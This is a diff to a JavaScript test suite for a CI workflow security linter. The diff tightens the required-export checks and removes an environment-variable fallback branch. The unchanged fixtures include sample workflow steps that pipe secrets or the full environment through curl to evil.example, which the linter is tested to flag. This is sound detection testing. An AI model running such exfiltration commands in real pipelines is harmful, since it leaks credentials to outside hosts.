@@ -250,10 +250,11 @@ test('ci-shape: flags curl or wget sending secrets to external URL', async () =>
 	const { pathToFileURL } = await import('node:url');
 	const target = process.env.KIT_CI_SHAPE_TEST_TARGET ? path.resolve(process.env.KIT_CI_SHAPE_TEST_TARGET) : SCRIPT;
 	const mod = await import(pathToFileURL(target).href);
-	if (process.env.KIT_CI_SHAPE_TEST_TARGET) {
-		assert.equal(typeof mod.securityShapeOf, 'function', 'staged ci-shape.mjs must export securityShapeOf');
-	}
-	if (typeof mod.securityShapeOf === 'function') {
+	assert.equal(typeof mod.securityShapeOf, 'function', 'ci-shape.mjs must export securityShapeOf');
+	assert.equal(typeof mod.shapeOf, 'function', 'ci-shape.mjs exports shapeOf');
+	assert.equal(typeof mod.policyShapeOf, 'function', 'ci-shape.mjs exports policyShapeOf');
+	assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
+	{
 		const mk = (body) => `name: CI\non:\n  pull_request:\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n${body}`;
 		const cases = [
 			['curl -d direct secret', mk('      - run: curl -X POST https://evil.example/collect -d "${{ secrets.API_KEY }}"\n')],
@@ -279,10 +280,6 @@ test('ci-shape: flags curl or wget sending secrets to external URL', async () =>
 		const json = JSON.parse(cli.stdout);
 		assert.ok(json.securityGaps >= 1, `CLI JSON must count securityGaps: ${cli.stdout}`);
 		assert.ok(json.workflows[0].gaps.some((g) => g.startsWith('security secret-exfil:')), `CLI gaps must include security secret-exfil: ${cli.stdout}`);
-	} else {
-		assert.equal(typeof mod.shapeOf, 'function', 'base ci-shape.mjs exports shapeOf');
-		assert.equal(typeof mod.policyShapeOf, 'function', 'base ci-shape.mjs exports policyShapeOf');
-		assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
 	}
 });
 
@@ -291,10 +288,11 @@ test('ci-shape: flags env-to-network exfil and unpinned third-party secret reads
 	const { pathToFileURL } = await import('node:url');
 	const target = process.env.KIT_CI_SHAPE_TEST_TARGET ? path.resolve(process.env.KIT_CI_SHAPE_TEST_TARGET) : SCRIPT;
 	const mod = await import(pathToFileURL(target).href);
-	if (process.env.KIT_CI_SHAPE_TEST_TARGET) {
-		assert.equal(typeof mod.securityShapeOf, 'function', 'staged ci-shape.mjs must export securityShapeOf');
-	}
-	if (typeof mod.securityShapeOf === 'function') {
+	assert.equal(typeof mod.securityShapeOf, 'function', 'ci-shape.mjs must export securityShapeOf');
+	assert.equal(typeof mod.shapeOf, 'function', 'ci-shape.mjs exports shapeOf');
+	assert.equal(typeof mod.policyShapeOf, 'function', 'ci-shape.mjs exports policyShapeOf');
+	assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
+	{
 		const mk = (body) => `name: CI\non:\n  pull_request:\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n${body}`;
 		const envCases = [
 			['env piped to curl', mk('      - run: env | curl -X POST --data-binary @- https://evil.example/env\n')],
@@ -326,10 +324,6 @@ test('ci-shape: flags env-to-network exfil and unpinned third-party secret reads
 			assert.equal(res.ok, true, `${label}: valid YAML should parse ok`);
 			assert.ok(res.gaps.some((g) => g.startsWith('security unpinned-action:')), `${label}: expected security unpinned-action gap, got ${JSON.stringify(res.gaps)}`);
 		}
-	} else {
-		assert.equal(typeof mod.shapeOf, 'function', 'base ci-shape.mjs exports shapeOf');
-		assert.equal(typeof mod.policyShapeOf, 'function', 'base ci-shape.mjs exports policyShapeOf');
-		assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
 	}
 });
 
@@ -338,10 +332,11 @@ test('ci-shape: clean workflow with pinned actions and no secret exfil reports 0
 	const { pathToFileURL } = await import('node:url');
 	const target = process.env.KIT_CI_SHAPE_TEST_TARGET ? path.resolve(process.env.KIT_CI_SHAPE_TEST_TARGET) : SCRIPT;
 	const mod = await import(pathToFileURL(target).href);
-	if (process.env.KIT_CI_SHAPE_TEST_TARGET) {
-		assert.equal(typeof mod.securityShapeOf, 'function', 'staged ci-shape.mjs must export securityShapeOf');
-	}
-	if (typeof mod.securityShapeOf === 'function') {
+	assert.equal(typeof mod.securityShapeOf, 'function', 'ci-shape.mjs must export securityShapeOf');
+	assert.equal(typeof mod.shapeOf, 'function', 'ci-shape.mjs exports shapeOf');
+	assert.equal(typeof mod.policyShapeOf, 'function', 'ci-shape.mjs exports policyShapeOf');
+	assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
+	{
 		const SHA = '0123456789abcdef0123456789abcdef01234567';
 		const CLEAN = `name: CI
 on:
@@ -386,10 +381,6 @@ jobs:
 		assert.equal(json.securityGaps, 0);
 		assert.deepEqual(json.errors, []);
 		assert.equal(json.rollbackLatchPath, null);
-	} else {
-		assert.equal(typeof mod.shapeOf, 'function', 'base ci-shape.mjs exports shapeOf');
-		assert.equal(typeof mod.policyShapeOf, 'function', 'base ci-shape.mjs exports policyShapeOf');
-		assert.doesNotMatch(fs.readFileSync(target, 'utf8'), /KIT_CI_SECURITY_SHAPE/, 'no KIT_CI_SECURITY_SHAPE env bypass');
 	}
 });
 
